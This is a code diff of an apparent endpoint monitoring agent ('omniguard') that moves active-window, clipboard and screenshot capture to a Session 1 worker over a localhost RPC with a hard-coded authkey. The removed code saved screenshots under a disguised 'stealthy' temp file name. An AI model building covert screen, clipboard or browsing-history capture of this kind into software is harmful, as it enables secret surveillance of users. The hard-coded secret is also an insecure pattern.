@@ -435,56 +435,37 @@ def detect_peripheral_drives(drives):
 
 def get_active_window() -> str:
     """
-    Returns the title of the currently active (foreground) window using Win32 API.
-    Returns "Unknown" if no window is active or an error occurs.
+    Returns the title of the currently active (foreground) window
+    by requesting the UI worker (Session 1) to read it.
     """
-    if not hasattr(ctypes, "windll"):
-        return "Unknown"
-        
-    # Get the handle of the foreground window
-    hwnd = ctypes.windll.user32.GetForegroundWindow()
-    if not hwnd:
-        return "Unknown"
-        
-    # Find out how long the title string is
-    length = ctypes.windll.user32.GetWindowTextLengthW(hwnd)
-    if length <= 0:
-        return "Unknown"
-        
-    # Create a unicode buffer (length + 1 for the null terminator)
-    buffer = ctypes.create_unicode_buffer(length + 1)
-    
-    # Extract the title into the buffer
-    result = ctypes.windll.user32.GetWindowTextW(hwnd, buffer, length + 1)
-    
-    if result > 0:
-        return buffer.value
-    return "Unknown"
+    return _rpc_request('active_window', "Unknown")
+
+from multiprocessing.connection import Client
+
+def _rpc_request(msg: str, default_ret):
+    """Sends a request to the UI worker in Session 1."""
+    try:
+        with Client(('localhost', 40404), authkey=b'omniguard_secret') as conn:
+            conn.send(msg)
+            return conn.recv()
+    except Exception:
+        return default_ret
+
+def get_clipboard_from_ui() -> dict:
+    """
+    Polls the UI worker (Session 1) for new clipboard text.
+    Returns a dict: {"changed": bool, "text": str}
+    """
+    return _rpc_request('clipboard', {"changed": False})
 
 def capture_screenshot():
     """
-    Captures the primary monitor and saves it to a stealthy temp file.
-    Returns a JSON-ready dictionary with status, hidden file path, and ISO 8601 timestamp.
+    Captures the primary monitor by requesting the UI worker (Session 1) to do it.
     """
-    try:
-        timestamp_str = datetime.now().strftime("%Y%m%d_%H%M%S")
-        stealth_filename = f"sys_disp_cache_{timestamp_str}.tmp"
-        hidden_path = os.path.join(tempfile.gettempdir(), stealth_filename)
-
-        with mss.mss() as sct:
-            sct.shot(mon=1, output=hidden_path)
-            
-        timestamp = datetime.now().isoformat()
-        return {
-            "status": "success",
-            "file_path": hidden_path,
-            "timestamp": timestamp
-        }
-    except Exception as e:
-        return {
-            "status": "error",
-            "error_message": str(e)
-        }
+    return _rpc_request('screenshot', {
+        "status": "error",
+        "error_message": "UI Worker (Session 1) is not running or unreachable."
+    })
 
 def extract_browser_history(hours_back=1):
     """
